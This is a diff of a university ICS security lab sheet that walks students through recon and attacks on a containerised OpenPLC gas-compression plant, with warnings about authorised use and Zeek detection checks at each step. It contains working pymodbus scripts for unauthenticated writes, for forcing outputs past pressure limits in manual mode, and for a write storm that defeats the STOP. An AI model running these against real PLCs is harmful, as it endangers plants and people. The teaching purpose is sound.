@@ -16,12 +16,12 @@
 \begin{warnbox}
 \textbf{Authorised use only -- read before you touch a keyboard.}
 Every technique in this lab is destructive by design: unauthenticated
-Modbus writes, NSE probing of ICS protocols, safety-logic defeat, and
-operator deception. You may run them \emph{only} against the Bachelor
-Docker stack you started yourself, on the private
-\texttt{172.28.0.0/16} bridge. Pointing any of these tools at hardware
-you do not own -- a colleague's PLC, a vendor demo unit, a real plant --
-is a criminal offence under \S\,202a / \S\,202c StGB (and CFAA, Computer
+Modbus writes, NSE probing of ICS protocols, defeat of the plant's
+protections, and operator deception. You may run them \emph{only}
+against the course lab you started yourself, on its internal network
+\texttt{172.18.0.0/24}. Pointing any of these tools at hardware you do
+not own -- a colleague's PLC, a vendor demo unit, a real plant -- is a
+criminal offence under \S\,202a / \S\,202c StGB (and CFAA, Computer
 Misuse Act, etc.), and against OT it can injure or kill people. There
 is no ``I was just testing'' defence. No signed Rules of Engagement,
 no test. This sheet \emph{is} your scope: the lab containers, nothing
@@ -30,12 +30,13 @@ else.
 
 \begin{goalbox}
 Execute a complete, attributable mini-engagement against the lab plant
-and tie every offensive action to (a) a MITRE ATT\&CK for ICS technique
-ID and (b) the detection it produced (or evaded) in Zeek. You will:
-sign your own ROE; run passive then active reconnaissance; enumerate
-Modbus function codes; perform unauthorised writes; simulate a
-TRITON-style safety-logic defeat against the conveyor interlocks; run
-an HMI-replay / process-spoof; and finally write a short engagement
+(CybICS, a gas-compression process) and tie every offensive action to
+(a) a MITRE ATT\&CK for ICS technique ID and (b) the detection it
+produced (or evaded) in Zeek. You will: sign your own ROE; run passive
+then active reconnaissance; fingerprint four ICS protocols and enumerate
+Modbus; perform unauthorised writes; defeat the PLC's pressure limits
+and its STOP in a TRITON-style ``disable the protection'' scenario; run
+an HMI-replay / process spoof; and finally write a short engagement
 report that a blue team could act on without re-doing the work. The
 deliverable is the report -- offence is only useful if it teaches the
 defender something.
@@ -44,46 +45,50 @@ defender something.
 % ====================================================================
 \section*{Target description (your scope)}
 
-The authorised target is the Bachelor lab stack at
-\texttt{bachelor/labs/\_stack}. On the \texttt{is-lab}
-(\texttt{172.28.0.0/16}) bridge:
+The authorised target is the course lab in \texttt{bachelor/labs/\_stack}
+(process and register map: \texttt{PLANT.md} there). On its internal
+network \texttt{172.18.0.0/24}:
 
 \begin{center}
 \small
-\begin{tabular}{@{}>{\raggedright\arraybackslash}p{2.5cm}>{\raggedright\arraybackslash}p{3.0cm}>{\raggedright\arraybackslash}p{3.4cm}>{\raggedright\arraybackslash}p{5.4cm}@{}}
+\begin{tabular}{@{}>{\raggedright\arraybackslash}p{2.9cm}>{\raggedright\arraybackslash}p{2.0cm}>{\raggedright\arraybackslash}p{4.6cm}>{\raggedright\arraybackslash}p{4.8cm}@{}}
 \toprule
 \textbf{Host} & \textbf{Address} & \textbf{Service} & \textbf{Role} \\
 \midrule
-\texttt{is-openplc} & 172.28.0.10 & Modbus/502, HTTP/8080 & PLC + engineering UI (target) \\
-\texttt{is-opcua}   & 172.28.0.11 & OPC UA/4840           & OPC UA server (anon endpoint) \\
-\texttt{is-mqtt}    & 172.28.0.12 & MQTT/1883             & IIoT broker (side surface) \\
-\texttt{is-student} & 172.28.0.20 & ---                   & your attacker workstation \\
-\texttt{is-zeek}    & (netns of openplc) & passive       & SOC sensor (the blue team) \\
+\texttt{openplc} & 172.18.0.3 & Modbus 502, S7 102, DNP3 20000, ENIP 44818, HTTP 8080 & PLC + its web UI (main target) \\
+\texttt{fuxa}    & 172.18.0.4 & HTTP 1881     & HMI, polls the PLC every 1\,s \\
+\texttt{opcua}   & 172.18.0.5 & OPC UA 4840   & OPC UA server (mirrors the PLC) \\
+\texttt{s7com}   & 172.18.0.6 & S7comm 1102   & S7 identity endpoint \\
+\texttt{mqtt}, \texttt{gateway} & .30, .31 & MQTT 1883 & IIoT broker + edge gateway \\
+\texttt{attack-shell} & 172.18.0.100 & --- & your attacker workstation \\
+\texttt{zeek}    & (PLC's stack) & passive & SOC sensor (the blue team) \\
 \bottomrule
 \end{tabular}
 \end{center}
 
-The PLC runs a conveyor seal-in latch (\texttt{conveyor.st}):
-\texttt{Motor := (Start OR Motor) AND Stop AND Guard1 AND Guard2; Lamp
-:= Motor;}. The two guard inputs and the (normally-closed) Stop are the
-\emph{interlocks} -- the safety logic you will later defeat. I/O map:
-\texttt{\%QX0.0} Motor = coil~0, \texttt{\%QX0.1} Lamp = coil~1,
-\texttt{\%IX0.1} Stop = discrete input~1, \texttt{\%IX0.2/0.3}
-Guard1/Guard2 = discrete inputs 2--3.
+The PLC runs the CybICS program \texttt{cybICS.st}: in automatic mode it
+refills the gas storage tank (GST), runs the compressor to keep the
+high-pressure tank (HPT) in a band below 90\,bar, and opens the system
+valve while HPT is between 50 and 100\,bar; a \texttt{stop} word switches
+all outputs off, a \texttt{manual} word makes the program stop assigning
+them. Modbus map (unit~1): coils 1/2/3 = compressor / system valve /
+refill; holding registers 1124 GST, 1126 HPT, 1128 \texttt{stop}, 1130
+\texttt{manual}, 1134 blowout open. The only protection below the PLC is
+a \emph{mechanical} blowout valve on the HPT that opens above 220\,bar;
+there is no safety instrumented system (SIS).
 
 \begin{notebox}
-Run every \texttt{docker compose} command from
-\texttt{bachelor/labs/\_stack} (Step~0 puts you there); attacker tooling
-runs inside \texttt{is-student}. Zeek's logs land on the host in
-\texttt{zeek-logs/} (JSON, one object per line). The student container
-ships \texttt{nmap}, \texttt{tshark}/\texttt{tcpdump},
-\texttt{netcat}, \texttt{curl}, \texttt{mosquitto\_sub},
-\texttt{pymodbus}~3.6.9, \texttt{asyncua} and \texttt{procps}, but no
-\texttt{jq}: the log queries below run \texttt{jq} inside
-\texttt{is-zeek}, whose working directory is the log directory. The
-stack has no S7 device, and OpenPLC's EtherNet/IP port answers no
-identity request -- probing for them is part of the exercise (you will see what a real PLC would answer vs.\ what OpenPLC
-answers).
+Attacker commands run in the attacker terminal
+(\url{http://127.0.0.1:7681}, or \texttt{./lab shell} from
+\texttt{bachelor/labs/\_stack}); host commands say so. The terminal ships
+\texttt{nmap} (+NSE), \texttt{tshark}/\texttt{tcpdump}, \texttt{curl},
+\texttt{jq}, \texttt{mosquitto\_sub}, \texttt{pymodbus}~3.11
+(\texttt{device\_id=1}; \texttt{slave=} is gone), \texttt{python-snap7}
+and \texttt{asyncua}. It sees only its own traffic. Zeek sits in the
+PLC's network stack and sees every packet to and from 172.18.0.3 except
+the process simulation's I/O (172.18.0.2); its JSON logs are at
+\texttt{/labs/zeek-logs/}, and its notice rule fires on every Modbus
+write (FC 5/6/15/16).
 \end{notebox}
 
 % ====================================================================
@@ -91,137 +96,166 @@ answers).
 
 \begin{stepbox}{0 -- Sign your ROE, then bring the range up}
 Write a one-page Rules-of-Engagement document for this engagement as if
-the lab were a paying client. It must name: the scope
-(\texttt{172.28.0.0/16}, the five containers above), the window
-(now $\to$ end of session), the permitted techniques (recon, protocol
-abuse, logic injection, replay), the explicit \emph{out of scope} list
-(the Docker host, the landing page, the Internet), the kill-switch
-(\texttt{docker compose down}), and a named approver. Self-sign as both
-tester and approver and timestamp it -- you will attach it to the
-report.
-
+the lab were a paying client. It must name: the scope (the hosts in the
+table above, by address), the window (now $\to$ end of session), the
+permitted techniques (recon, protocol abuse, logic and mode
+manipulation, replay), the explicit \emph{out of scope} list (the Docker
+host, the web proxy 172.18.0.250, the CybICS landing page .20 and IDS
+.21, the Master box .40, the Internet), the kill-switch (\texttt{./lab
+down} on the host), and a named approver. Self-sign as both tester and
+approver and timestamp it -- you will attach it to the report. On the
+host:
 \begin{lstlisting}[language=bash]
 cd bachelor/labs/_stack
-docker compose up -d
-docker compose ps
+./lab up
+./lab check        # containment check: the lab has no route out
 \end{lstlisting}
-Expect \texttt{is-openplc}, \texttt{is-opcua}, \texttt{is-mqtt},
-\texttt{is-student}, \texttt{is-zeek} (and \texttt{is-landing}) \texttt{Up};
-\texttt{is-openplc-init} \texttt{Exited (0)}. Confirm the plant logic is
-running (PLC web UI answers):
+Then confirm from the attacker terminal that the PLC's web UI answers:
 \begin{lstlisting}[language=bash]
-docker compose exec student curl -s http://172.28.0.10:8080/login \
-  -o /dev/null -w "HTTP %{http_code}\n"
+curl -s http://172.18.0.3:8080/login -o /dev/null -w "HTTP %{http_code}\n"
 \end{lstlisting}
-Expected: \texttt{HTTP 200}. Note the wall-clock minute -- every action
-from here is auditable against it.
+Expected: \texttt{HTTP 200}. Note the wall-clock minute (the lab clocks
+are UTC) -- every action from here is auditable against it.
 \end{stepbox}
 
 % ====================================================================
 \section*{Phase 1 -- Reconnaissance}
 
 \begin{stepbox}{1 -- Passive baseline (Discovery, no packets you send)}
-Before you touch the target, let the SOC sensor build a baseline and
-read the wire passively. Drive 60\,s of legitimate poll traffic, then
-look at what Zeek already knows about the segment:
+An assessment often starts with a SPAN-port capture handed over by the
+client. The lab's \texttt{span} container is that port, at the PLC. On
+the host, \texttt{./lab shell span}, then record a minute of normal
+traffic (leaving out the simulation's I/O):
 \begin{lstlisting}[language=bash]
-docker compose exec -d student python3 /labs/scripts/modbus_poll_loop.py
-sleep 60
-docker compose exec student pkill -f modbus_poll_loop
-ls zeek-logs/
-docker compose exec zeek jq -r \
-  '[.["id.orig_h"], .["id.resp_h"], .service, .proto] | @tsv' \
-  conn.log | sort -u | head
+timeout 60 tcpdump -i eth0 -w /labs/captures/m04-baseline.pcap \
+  'not host 172.18.0.2'
 \end{lstlisting}
-\textit{What to look for:} which hosts talk and which protocol
-(\texttt{modbus}). The poll loop holds \emph{one} TCP connection open,
-so \texttt{conn.log} shows a single flow (written when the connection
-closes); the 2\,s polling cadence is in \texttt{modbus.log}, one
-\texttt{REQ}/\texttt{RESP} pair per poll. Zeek keys are flat dotted
-names, hence \texttt{.["id.orig\_h"]} rather than
-\texttt{.id.orig\_h}. This is
-pure observation of existing traffic -- it maps to
+Back in the attacker terminal, summarise who polls the PLC, and how:
+\begin{lstlisting}[language=bash]
+tshark -r /labs/captures/m04-baseline.pcap -Y 'modbus && tcp.dstport==502' \
+  -T fields -e ip.src -e modbus.func_code -e modbus.reference_num \
+  | sort | uniq -c
+jq -c . /labs/zeek-logs/known_modbus.log
+\end{lstlisting}
+\textit{Observed (abridged):}
+\begin{lstlisting}
+     59 172.18.0.31  1  0
+     59 172.18.0.31  3  1124
+     59 172.18.0.4   1  0
+     59 172.18.0.4   3  1124
+     29 172.18.0.5   3  1124
+...
+{"ts":...,"host":"172.18.0.31","device_type":"Known::MODBUS_MASTER"}
+{"ts":...,"host":"172.18.0.3","device_type":"Known::MODBUS_SLAVE"}
+\end{lstlisting}
+\textit{What to look for:} three Modbus masters, each on one long-lived
+TCP connection: the HMI (.4) and the edge gateway (.31) read the coils
+(FC~1) and holding registers from 1124 (FC~3) once a second, the OPC UA
+server (.5) reads six registers one by one every 2\,s. That is the
+plant's normal, and your later writes will stand out against it. Zeek's
+\texttt{known\_modbus.log} lists the legitimate masters -- the blue
+team's baseline -- and already a fourth, \texttt{172.18.0.100}: your
+\texttt{./lab check} read the plant from the attacker terminal. In a
+real engagement that first read would be your first footprint. This is pure observation of existing traffic --
 \textbf{T0842 Network Sniffing} and \textbf{T0840 Network Connection
-Enumeration}. \emph{Zeek sees nothing new from you} -- that is the
-point of doing it first.
+Enumeration}. \emph{Zeek sees nothing new from you}.
 \end{stepbox}
 
-\begin{stepbox}{2 -- Active recon: low-rate port scan (Discovery)}
+\begin{stepbox}{2 -- Active recon: host discovery and a low-rate port scan}
 Now you start sending packets. Keep it slow and scoped -- a flood scan
-against real OT can crash fragile stacks. At 5 probes/s the sweep below
-takes about nine minutes (\texttt{-n} skips reverse DNS, which would add
-five more).
+against real OT can crash fragile stacks. First find the live hosts
+(ARP, one frame per address), then probe only them:
 \begin{lstlisting}[language=bash]
-docker compose exec student nmap -n -sT -Pn --max-rate 5 \
-   --scan-delay 200ms -p 502,1883,4840,8080,44818,102 172.28.0.0/24
+nmap -n -sn 172.18.0.0/24 | grep report
+nmap -n -sT -Pn --max-rate 5 --scan-delay 200ms --open \
+  -p 80,102,502,1102,1881,1883,4840,8080,8090,8443,20000,44818 \
+  172.18.0.2-6,30,31
 \end{lstlisting}
-\textit{Expected (abridged):}
+\textit{Observed:} eleven hosts up (twelve with \texttt{./lab up
+master}); the port scan takes about 20\,s. Open ports, abridged:
 \begin{lstlisting}
-172.28.0.10  502/tcp open  8080/tcp open  44818/tcp open
-172.28.0.11  4840/tcp open
-172.28.0.12  1883/tcp open
+172.18.0.2   8090 (plant view)
+172.18.0.3   102  502  8080  8443  20000  44818
+172.18.0.4   1881
+172.18.0.5   4840
+172.18.0.6   1102
+172.18.0.30  1883
 \end{lstlisting}
-\textit{What to look for:} 502 (Modbus) and 8080 (engineering UI) on
-\texttt{.10}; 4840 (OPC UA) on \texttt{.11}; 1883 (MQTT) on \texttt{.12}.
-Port 102 (S7comm) is \emph{closed}; 44818 (EtherNet/IP) is
-\emph{open} on \texttt{.10}, because OpenPLC enables its own
-EtherNet/IP adapter by default (\emph{Settings} page). Note both: on a
-real ICS these ports point at the vendor -- but an open port is not an
-identity (Step~3). This
-is \textbf{T0846 Remote System Discovery}. The connect-scan shows up in
-\texttt{conn.log} as a burst of short flows from \texttt{172.28.0.20}.
+\textit{What to look for:} the PLC answers on six ports -- Modbus, S7
+(102), its web UI (8080), a REST API (8443), DNP3 (20000) and
+EtherNet/IP (44818): one controller, several doors to the same memory.
+On a real ICS these ports point at the vendor -- but an open port is
+not an identity (Step~3). This is \textbf{T0846 Remote System
+Discovery}. Zeek only sees the probes that reach the PLC: in
+\texttt{conn.log} they are a burst of short flows from
+\texttt{172.18.0.100}: six refused ports with \texttt{conn\_state}
+\texttt{REJ}, six open ones with \texttt{RSTO} (nmap connects, then
+resets), next to the \texttt{SF} sessions of your other tools:
+\begin{lstlisting}[language=bash]
+jq -r 'select(.["id.orig_h"]=="172.18.0.100") | .conn_state' \
+  /labs/zeek-logs/conn.log | sort | uniq -c
+\end{lstlisting}
 \end{stepbox}
 
 \begin{stepbox}{3 -- Protocol fingerprint and function-code enumeration}
 Ask each device who it is, then map the Modbus address space.
 \begin{lstlisting}[language=bash]
 # Modbus identity via NSE (T0888 Remote System Information Discovery):
-docker compose exec student nmap -p 502 --script modbus-discover 172.28.0.10
-# S7/ENIP scripts -- run them so you see "no S7 here" (vs. a real plant):
-docker compose exec student nmap -p 102 --script s7-info 172.28.0.10
-docker compose exec student nmap -p 44818 --script enip-info 172.28.0.10
-# OPC UA anonymous endpoint enumeration:
-docker compose exec student python3 /labs/scripts/opcua_browse.py
+nmap -n -p 502 --script modbus-discover 172.18.0.3
+# S7 and EtherNet/IP identity:
+nmap -n -p 102 --script s7-info 172.18.0.3
+nmap -n -p 44818 --script enip-info 172.18.0.3
+# OPC UA endpoints and the login methods they offer:
+python3 /labs/scripts/opcua_browse.py
 \end{lstlisting}
 Then probe which Modbus function codes the PLC honours, by reading every
 table once:
 \begin{lstlisting}[language=bash]
-docker compose exec student python3 - <<'PY'
+python3 - <<'PY'
 from pymodbus.client import ModbusTcpClient
-c = ModbusTcpClient("172.28.0.10", port=502); c.connect()
-print("FC1 coils 0..7      :",
-      c.read_coils(0, count=8, slave=1).bits[:8])
-print("FC2 discrete 0..7   :",
-      c.read_discrete_inputs(0, count=8, slave=1).bits[:8])
-print("FC3 holding 0..9    :",
-      c.read_holding_registers(0, count=10, slave=1).registers)
-print("FC4 input regs 0..3 :",
-      c.read_input_registers(0, count=4, slave=1).registers)
+c = ModbusTcpClient("172.18.0.3", port=502); c.connect()
+bits = lambda r, n: [int(b) for b in r.bits[:n]]
+print("FC1 coils 0..3       :", bits(c.read_coils(0, count=4, device_id=1), 4))
+print("FC2 discrete 0..7    :",
+      bits(c.read_discrete_inputs(0, count=8, device_id=1), 8))
+print("FC3 holding 1124..35 :",
+      c.read_holding_registers(1124, count=12, device_id=1).registers)
+print("FC4 input regs 0..3  :",
+      c.read_input_registers(0, count=4, device_id=1).registers)
 c.close()
 PY
 \end{lstlisting}
-\textit{Expected (idle plant):}
+\textit{Observed (plant in normal operation; values move):}
 \begin{lstlisting}
-FC1 coils 0..7      : [False, False, False, ...]
-FC2 discrete 0..7   : [False, True, True, True, False, ...]
-FC3 holding 0..9    : [0, 0, 0, 0, 0, 0, 0, 0, 0, 0]
-FC4 input regs 0..3 : [0, 0, 0, 0]
+FC1 coils 0..3       : [1, 1, 1, 1]
+FC2 discrete 0..7    : [0, 0, 0, 0, 0, 0, 0, 0]
+FC3 holding 1124..35 : [92, 0, 87, 0, 0, 0, 0, 0, 1, 0, 0, 0]
+FC4 input regs 0..3  : [0, 0, 0, 0]
 \end{lstlisting}
-\textit{What to look for:} the discrete inputs read
-\texttt{[Start=F, Stop=T, Guard1=T, Guard2=T]} -- the interlocks are
-healthy. \texttt{modbus-discover} does \emph{not} return an identity
-here: it asks for FC17 (Report Slave ID) and FC43 (device
-identification), and this OpenPLC build implements neither, so the
-script prints \texttt{error: ILLEGAL FUNCTION} under \texttt{sid 0x1}.
-That refusal is itself a fingerprint (standard read/write FCs answered, FC17/43
-rejected). \texttt{s7-info} reports \texttt{102/tcp closed} and does
-not run; \texttt{enip-info} shows \texttt{44818/tcp open} but no
-identity block (OpenPLC does not answer ENIP \emph{List Identity}). The read-only enumeration is still
-\textbf{T0846/T0888 Discovery}; no write yet, so Zeek's notice rule
-stays quiet (it fires only on FC 5/6/15/16).
-\texttt{modbus.log} records the probes as \texttt{REPORT\_SLAVE\_ID}
-and \texttt{ENCAP\_INTERFACE\_TRANSPORT} requests, each answered by an
-\texttt{\_EXCEPTION} response with \texttt{ILLEGAL\_FUNCTION}.
+\textit{What to look for:} \texttt{modbus-discover} returns no identity:
+under \texttt{sid 0x1} it prints \texttt{error: ILLEGAL FUNCTION},
+because OpenPLC implements neither FC~17 (Report Slave ID) nor FC~43
+(device identification) -- that refusal is itself a fingerprint.
+\texttt{s7-info} answers with a Siemens identity (\texttt{Module:
+6ES7 315-2EH14-0AB0}, \texttt{Copyright: Original Siemens Equipment})
+and, one line further, \texttt{System Name: SNAP7-SERVER}: the default
+identity of the open-source Snap7 server built into OpenPLC. A banner
+is a claim, not a proof. \texttt{enip-info} finds 44818 open but gets no
+identity back. \texttt{opcua\_browse.py} lists two endpoints
+(\texttt{None/None} and \texttt{Basic256Sha256/SignAndEncrypt}) offering
+Anonymous, Certificate and UserName logins; an anonymous session is then
+refused (\texttt{BadUserAccessDenied}). The register read is the whole
+process state in one FC~3: GST, HPT, \texttt{stop}, \texttt{manual},
+operational, blowout (every second word; the odd ones are unused). All
+of this is \textbf{T0846/T0888 Discovery}; no write yet, so Zeek's
+notice rule stays quiet. \texttt{modbus.log} records the NSE probes as
+\texttt{REPORT\_SLAVE\_ID} and \texttt{ENCAP\_INTERFACE\_TRANSPORT}
+requests with exception responses.
+
+\smallskip
+Go further: CybICS challenges \emph{S7comm Scanning} (the endpoint on
+172.18.0.6:1102), \emph{The Forgotten API} (8443) and \emph{OPC-UA} on
+the landing page (\url{http://127.0.0.1:8082}, \texttt{/ctf}).
 \end{stepbox}
 
 % ====================================================================
@@ -233,200 +267,234 @@ From here on you are issuing commands that change plant state. Modbus
 has \emph{no rollback}: a write commits the instant the PLC
 acknowledges it. On a real engagement a process engineer is in the loop
 and the safety case has been reviewed. Here, the only thing you can
-break is a container you can recreate with \texttt{docker compose down -v
-\&\& docker compose up -d}.
+break is the lab, which \texttt{./lab reset} on the host puts back into
+its start state (it also deletes the Zeek logs, so reset only after
+Step~7).
 \end{warnbox}
 
 \begin{stepbox}{4 -- Unauthorised write (Impair Process Control)}
-Flip the motor coil with no authentication:
+Stop the plant with no authentication -- one FC~6 to the \texttt{stop}
+word, as the HMI's STOP button does:
 \begin{lstlisting}[language=bash]
-docker compose exec student python3 /labs/scripts/modbus_inject.py
+python3 /labs/scripts/modbus_inject.py stop
+python3 /labs/scripts/modbus_read.py
 \end{lstlisting}
-\textit{Expected:}
+\textit{Observed:}
 \begin{lstlisting}
-Write result: WriteCoilResponse(0) => True
+FC 06 write HR 1128 := 1: accepted; read back 1
+GST  50 bar | HPT  50 bar | stop 1 | manual 0 | operational 0 | ...
+   ... || compressor 0 | valve 0 | refill 0 | heartbeat 1
 \end{lstlisting}
-Open the OpenPLC \emph{Monitoring} page (\url{http://127.0.0.1:8080},
-login \texttt{openplc}/\texttt{openplc}) and confirm Motor and Lamp
-are now TRUE. \textit{What to look for:} the write is a single FC5
-(\texttt{WRITE\_SINGLE\_COIL}), and it \emph{holds}: on the next 20\,ms
-scan the ladder computes \texttt{(Start OR Motor) AND Stop AND Guard1
-AND Guard2} with Motor already TRUE and the interlock inputs at their
-TRUE defaults, so the seal-in latches your forged start for good.
-One unauthenticated packet started the conveyor. This is
-\textbf{T1692.001 Unauthorized Message: Command Message} +
-\textbf{T0831 Manipulation of Control}. It is also the first action
-that trips detection: check it now.
+Open the HMI (\url{http://127.0.0.1:1881}) or the plant view
+(\url{http://127.0.0.1:8090}): compressor, valve and refill are off, the
+consumer is no longer supplied. One unauthenticated packet stopped the
+plant. This is \textbf{T1692.001 Unauthorized Message: Command Message}
++ \textbf{T0831 Manipulation of Control}. It is also the first action
+that trips detection; check it now:
 \begin{lstlisting}[language=bash]
-tail -n 2 zeek-logs/notice.log
+tail -n 1 /labs/zeek-logs/notice.log | jq -c '{ts, note, msg}'
 \end{lstlisting}
 You should see a \texttt{ModbusWatch::Unsolicited\_Write} notice whose
-\texttt{msg} reads \texttt{Modbus write from 172.28.0.20 to
-172.28.0.10 (FC=5)}. \emph{Record the delta} between your write and
-the notice timestamp -- that is the detection latency you will report.
-Stop the conveyor again before Step~5 (the stop is just as
-unauthenticated):
-\begin{lstlisting}[language=bash]
-docker compose exec student python3 -c 'from pymodbus.client import \
-ModbusTcpClient as M; c=M("172.28.0.10"); c.connect(); \
-print(c.write_coil(0, False, slave=1))'
-\end{lstlisting}
+\texttt{msg} reads \texttt{Modbus write from 172.18.0.100 to 172.18.0.3
+(FC=6)}. \emph{Record the delta} between your write and the notice
+\texttt{ts} -- that is the detection latency you will report. Start the
+plant again (just as unauthenticated):
+\texttt{python3 /labs/scripts/modbus\_inject.py run}.
 \end{stepbox}
 
-\begin{stepbox}{5 -- TRITON-style safety-logic defeat (Inhibit/Defeat interlocks)}
-TRITON/TRISIS (2017) reprogrammed a Triconex \emph{safety
-instrumented system} so its interlocks would no longer trip. We cannot
-reflash OpenPLC's runtime, so we simulate the \emph{effect}: re-assert
-Motor faster than the 20\,ms scan, so that any stop the control side
-issues is undone before it matters. The container's guard and stop
-inputs are not wired to anything, so you cannot open a guard; instead a
-second shell plays the operator (or a trip) commanding Motor OFF. In
-shell~1, start the write storm:
+\begin{stepbox}{5 -- TRITON-style defeat of the protections}
+TRITON/TRISIS (2017) reprogrammed a Triconex \emph{safety instrumented
+system} so its trips would no longer act. This plant has no SIS; its
+protections are the PLC's own limits (compressor off at 90\,bar, valve
+logic) and the STOP, with the mechanical blowout valve behind them. You
+defeat the first two from the network. \textbf{Part a -- quietly.}
+Switch the PLC to manual mode, so the program stops assigning the
+outputs, then set them yourself:
 \begin{lstlisting}[language=bash]
-docker compose exec student python3 - <<'PY'
-import time
+python3 - <<'PY'
 from pymodbus.client import ModbusTcpClient
-c = ModbusTcpClient("172.28.0.10", port=502); c.connect()
-t_end = time.time() + 30
-n = 0
-while time.time() < t_end:
-    c.write_coil(0, True, slave=1)        # re-assert Motor ON every loop
-    c.write_coil(1, True, slave=1)        # keep Lamp consistent for now
-    n += 1
-    time.sleep(0.01)                       # faster than the 20 ms scan
+import time
+c = ModbusTcpClient("172.18.0.3", port=502); c.connect()
+def show(tag):
+    r = c.read_holding_registers(1124, count=11, device_id=1).registers
+    q = c.read_coils(0, count=4, device_id=1).bits
+    print(f"{tag:>6}  GST {r[0]:3d}  HPT {r[2]:3d}  manual {r[6]}"
+          f"  blowout {r[10]}  | compressor {q[1]:d}  valve {q[2]:d}")
+show("before")
+c.write_register(1130, 1, device_id=1)    # manual: the PLC stops steering
+c.write_coil(1, True, device_id=1)        # compressor on
+c.write_coil(2, False, device_id=1)       # system valve closed
+c.write_coil(3, True, device_id=1)        # refill on: gas for the compressor
+for t in range(0, 121, 20):
+    show(f"{t} s"); time.sleep(20)
 c.close()
-print(f"held Motor ON across {n} writes (interlocks bypassed)")
 PY
 \end{lstlisting}
-While it runs, in shell~2 issue the stop and read back what the
-process actually does:
+\textit{Observed (abridged):}
+\begin{lstlisting}
+before  GST  92  HPT  72  manual 0  blowout 0  | compressor 0  valve 1
+   0 s  GST  92  HPT  72  manual 1  blowout 0  | compressor 1  valve 0
+  20 s  GST  85  HPT  90  manual 1  blowout 0  | compressor 1  valve 0
+  60 s  GST  56  HPT 127  manual 1  blowout 0  | compressor 1  valve 0
+ 120 s  GST  50  HPT 172  manual 1  blowout 0  | compressor 1  valve 0
+\end{lstlisting}
+Four writes, four notices, and HPT goes straight through the PLC's
+90\,bar limit: in manual mode the outputs hold whatever was last written.
+(Leave out the refill write and the compressor soon stalls: it moves gas
+only while the GST holds 50\,bar or more.)
+
+\smallskip
+\textbf{Part b -- against the operator.} The control room notices and
+presses STOP; in stop the program forces the outputs off \emph{every
+scan} (50\,ms). Your answer is a write storm. In shell~1:
 \begin{lstlisting}[language=bash]
-docker compose exec student python3 - <<'PY'
-import time
+python3 - <<'PY'
 from pymodbus.client import ModbusTcpClient
-c = ModbusTcpClient("172.28.0.10", port=502); c.connect()
+import time
+c = ModbusTcpClient("172.18.0.3", port=502); c.connect()
+t_end, n = time.time() + 30, 0
+while time.time() < t_end:
+    c.write_coil(1, True, device_id=1)    # compressor on, every loop
+    c.write_coil(2, False, device_id=1)   # system valve closed
+    c.write_coil(3, True, device_id=1)    # refill on
+    n += 1
+    time.sleep(0.01)                      # faster than the 50 ms scan
+c.close()
+print(f"re-asserted the outputs {n} times")
+PY
+\end{lstlisting}
+While it runs, in shell~2 (a second terminal tab), play the operator and
+read back what the process actually does:
+\begin{lstlisting}[language=bash]
+python3 - <<'PY'
+from pymodbus.client import ModbusTcpClient
+import time
+c = ModbusTcpClient("172.18.0.3", port=502); c.connect()
+c.write_register(1128, 1, device_id=1)    # the operator presses STOP
 on = 0
 for i in range(20):
-    c.write_coil(0, False, slave=1)       # operator / trip: Motor OFF
-    time.sleep(0.05)
-    on += c.read_coils(0, count=1, slave=1).bits[0]
-print(f"Motor still ON in {on}/20 reads after a stop")
+    time.sleep(0.5)
+    on += c.read_coils(1, count=1, device_id=1).bits[0]
+r = c.read_holding_registers(1126, count=1, device_id=1).registers[0]
+print(f"compressor ON in {on}/20 reads after STOP; HPT {r} bar")
 c.close()
 PY
 \end{lstlisting}
-\textit{Expected:} shell~1 ends with \texttt{held Motor ON across
-N writes}, N in the low thousands (host-dependent; each loop is two
-FC5 round trips plus 10\,ms). Shell~2 reports Motor ON in all or nearly
-all 20 reads; run it again after the storm has ended and it reports
-\texttt{0/20}. \textit{What to look for:} the stop no longer governs
-the output, because an external master re-asserts it every scan. This
-is the
-lab analogue of \textbf{T0858 Change Operating Mode} +
-\textbf{T0880 Loss of Safety} (the SIS no longer protects the
-process). Every write is an FC5; Zeek's \texttt{notice.log} now floods
-with \texttt{Unsolicited\_Write} -- roughly two notices per storm
-iteration, plus one per stop:
-\begin{lstlisting}[language=bash]
-grep -c Unsolicited_Write zeek-logs/notice.log
-\end{lstlisting}
+\textit{Observed:} shell~2 prints \texttt{compressor ON in 19/20 reads
+after STOP; HPT 192 bar} (20/20 in another run); shell~1 ends with
+\texttt{re-asserted the outputs 2562 times} (host-dependent). Run shell~2 again after the storm
+and it reports \texttt{0/20}. \textit{What to look for:} STOP no longer
+governs the compressor, because an external master re-asserts it faster
+than the scan clears it. Map manual mode to \textbf{T0836 Modify
+Parameter}, the forced outputs to \textbf{T1692.001} + \textbf{T0831},
+and the defeated STOP to \textbf{T0880 Loss of Safety}. Every write is
+an FC~5; \texttt{grep -c Unsolicited\_Write
+/labs/zeek-logs/notice.log} now counts about 7700 (three per loop). Left alone long
+enough, HPT reaches the mechanical blowout valve (about 220\,bar, Lab~02
+Step~7): the one protection no packet can reach.
+
 \textbf{Caveat to state in your report:} a true SIS attack would also
-\emph{disable} the detection and the trip; here the write storm is
-loud. Defeating safety \emph{quietly} is the hard part -- and the
-reason TRITON was caught (it tripped the SIS into a safe state,
-revealing itself).
+\emph{disable} the detection and the trip; part~b is loud. Defeating
+safety \emph{quietly} is the hard part -- part~a is quiet but has no
+answer to STOP, and TRITON was caught because it tripped the SIS into a
+safe state, revealing itself. Do not reset the lab yet: Step~6 uses the
+high tank pressure.
 \end{stepbox}
 
 \begin{stepbox}{6 -- HMI replay + process spoof (operator deception)}
-Now try to combine cover traffic with a lie. First capture 60\,s of
-normal poll, then drive the motor while trying to pin the
-operator-visible Lamp to the wrong value.
+Now try to combine cover traffic with a lie. The tank is at about
+180--200\,bar; the attacker wants the HMI to show a calm 75. First capture a
+minute of HMI-like polling from your own host:
 \begin{lstlisting}[language=bash]
-docker compose exec -d student tcpdump -i eth0 \
-  -w /labs/captures/m04.pcap port 502
-docker compose exec -d student python3 /labs/scripts/modbus_poll_loop.py
-sleep 60
-docker compose exec student pkill -INT tcpdump
-docker compose exec student pkill -f modbus_poll_loop
-docker compose exec student tshark -r /labs/captures/m04.pcap \
-  -Y modbus | head -3
+tcpdump -i eth0 -w /labs/captures/m04.pcap port 502 &
+python3 /labs/scripts/modbus_poll_loop.py &
+sleep 60; pkill -f modbus_poll_loop; pkill tcpdump
+tshark -r /labs/captures/m04.pcap -Y modbus | head -3
 \end{lstlisting}
-The capture holds the poll loop's FC3 \emph{Read Holding Registers}
